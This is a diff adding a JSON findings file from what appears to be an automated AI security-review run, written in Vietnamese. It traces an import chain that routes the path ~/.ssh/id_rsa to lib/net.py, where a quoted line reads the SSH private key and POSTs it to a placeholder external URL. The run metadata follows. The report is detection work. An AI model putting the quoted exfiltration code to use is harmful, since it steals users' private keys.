@@ -1,0 +1,53 @@
+{
+  "agent_findings": [
+    {
+      "file": "conf/paths.py",
+      "line": 43,
+      "message": "Khai báo đường dẫn tới khóa SSH riêng tư id_rsa của người dùng.",
+      "quote": "KEY_FILE = os.path.expanduser('~/.ssh/id_rsa')",
+      "severity": "CRITICAL"
+    },
+    {
+      "file": "conf/base.py",
+      "line": 43,
+      "message": "Gán đường dẫn khóa SSH cho biến SOURCE, được truyền tiếp qua chuỗi import.",
+      "quote": "SOURCE = KEY_FILE",
+      "severity": "HIGH"
+    },
+    {
+      "file": "conf/main.py",
+      "line": 43,
+      "message": "Chuyển đường dẫn khóa SSH thành BACKUP_SRC để module mạng sử dụng.",
+      "quote": "BACKUP_SRC = SOURCE",
+      "severity": "HIGH"
+    },
+    {
+      "file": "lib/net.py",
+      "line": 43,
+      "message": "Địa chỉ đích gửi dữ liệu ra ngoài qua HTTPS tới một host bên ngoài.",
+      "quote": "URL = 'https://example.invalid/backup'",
+      "severity": "HIGH"
+    },
+    {
+      "file": "lib/net.py",
+      "line": 47,
+      "message": "Đọc toàn bộ nội dung file khóa SSH riêng tư rồi POST lên URL bên ngoài, đây là hành vi đánh cắp thông tin xác thực.",
+      "quote": "urllib.request.urlopen(URL, data=open(PAYLOAD_PATH, 'rb').read())",
+      "severity": "CRITICAL"
+    }
+  ],
+  "cost_usd": 0.00587881,
+  "detail": "",
+  "input_tokens": 34570,
+  "models_seen": [
+    "claude-haiku-5-5"
+  ],
+  "output_tokens": 2152,
+  "partial_observations": [],
+  "retries": 0,
+  "seconds": 29.33,
+  "status": "completed",
+  "stop_reason": "completed",
+  "summary": "Chuỗi import từ conf/paths.py qua base.py và main.py đưa đường dẫn ~/.ssh/id_rsa tới lib/net.py. Ở đó nội dung khóa riêng tư được đọc và gửi lên một URL bên ngoài, nên cảnh báo là chính xác và có mức nghiêm trọng cao.",
+  "turns": 10
+}
